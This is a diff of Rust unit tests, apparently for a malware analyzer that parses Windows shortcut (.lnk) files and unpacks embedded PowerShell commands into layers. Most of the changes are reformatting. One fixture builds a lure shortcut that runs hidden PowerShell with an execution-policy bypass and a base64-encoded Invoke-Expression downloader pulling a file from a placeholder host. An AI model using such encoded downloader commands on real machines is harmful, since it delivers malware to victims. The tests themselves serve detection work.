@@ -1199,7 +1199,9 @@ fn shortcut(target: &str, arguments: &str) -> Vec<u8> {
     const HAS_ARGUMENTS: u32 = 0x20;
     const IS_UNICODE: u32 = 0x80;
     // HeaderSize, then LinkCLSID 00021401-0000-0000-C000-000000000046.
-    let mut lnk = vec![0x4C, 0, 0, 0, 0x01, 0x14, 0x02, 0, 0, 0, 0, 0, 0xC0, 0, 0, 0, 0, 0, 0, 0x46];
+    let mut lnk = vec![
+        0x4C, 0, 0, 0, 0x01, 0x14, 0x02, 0, 0, 0, 0, 0, 0xC0, 0, 0, 0, 0, 0, 0, 0x46,
+    ];
     lnk.resize(76, 0);
     lnk[20..24].copy_from_slice(&(HAS_RELATIVE_PATH | HAS_ARGUMENTS | IS_UNICODE).to_le_bytes());
     for field in [target, arguments] {
@@ -1225,15 +1227,26 @@ const POWERSHELL: &str = r"..\..\Windows\System32\WindowsPowerShell\v1.0\powersh
 fn shortcut_powershell_command_and_its_decoded_body_become_layers() {
     let body = "$a='C:\\Users\\Public\\Pictures\\Update.ps1';(New-Object Net.WebClient).DownloadFile('https://raw.example/x/LICENSE',$a)";
     let b64 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, body);
-    let script =
-        format!("Invoke-Expression([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('{b64}')))");
+    let script = format!(
+        "Invoke-Expression([Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('{b64}')))"
+    );
     let layers = shortcut_layers(POWERSHELL, &format!("-ep bypass -w hidden -c \"{script}\""));
 
     let command = layers.first().expect("command layer");
     assert_eq!(command.file_type, "powershell");
-    assert_eq!(command.encoding.as_deref(), Some(["lnk-command".to_owned()].as_slice()));
-    assert_eq!(command.sha256, crate::analyzers::utils::calculate_sha256(script.as_bytes()));
-    assert!(command.path.starts_with("lure.lnk##lnk-command@"), "{}", command.path);
+    assert_eq!(
+        command.encoding.as_deref(),
+        Some(["lnk-command".to_owned()].as_slice())
+    );
+    assert_eq!(
+        command.sha256,
+        crate::analyzers::utils::calculate_sha256(script.as_bytes())
+    );
+    assert!(
+        command.path.starts_with("lure.lnk##lnk-command@"),
+        "{}",
+        command.path
+    );
 
     let decoded = layers
         .iter()
@@ -1249,7 +1262,10 @@ fn shortcut_encoded_command_layer_is_the_decoded_script() {
     let b64 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, utf16);
     let layers = shortcut_layers(POWERSHELL, &format!("-nop -enc {b64}"));
     let command = layers.first().expect("encoded command layer");
-    assert_eq!(command.sha256, crate::analyzers::utils::calculate_sha256(body.as_bytes()));
+    assert_eq!(
+        command.sha256,
+        crate::analyzers::utils::calculate_sha256(body.as_bytes())
+    );
     assert_eq!(
         command.encoding.as_deref(),
         Some(["lnk-command".to_owned(), "base64-utf16le".to_owned()].as_slice())
@@ -1261,10 +1277,22 @@ fn shortcut_encoded_command_layer_is_the_decoded_script() {
 #[test]
 fn shortcut_without_inline_script_yields_no_layer() {
     for (target, arguments) in [
-        (r"..\..\Program Files\Editor\editor.exe", "-c \"open the recent documents list\""),
-        (POWERSHELL, r"-ExecutionPolicy Bypass -File C:\Tools\backup.ps1"),
-        (r"..\..\Windows\System32\wscript.exe", r#""C:\Users\Public\a.vbs""#),
+        (
+            r"..\..\Program Files\Editor\editor.exe",
+            "-c \"open the recent documents list\"",
+        ),
+        (
+            POWERSHELL,
+            r"-ExecutionPolicy Bypass -File C:\Tools\backup.ps1",
+        ),
+        (
+            r"..\..\Windows\System32\wscript.exe",
+            r#""C:\Users\Public\a.vbs""#,
+        ),
     ] {
-        assert!(shortcut_layers(target, arguments).is_empty(), "{target} {arguments}");
+        assert!(
+            shortcut_layers(target, arguments).is_empty(),
+            "{target} {arguments}"
+        );
     }
 }
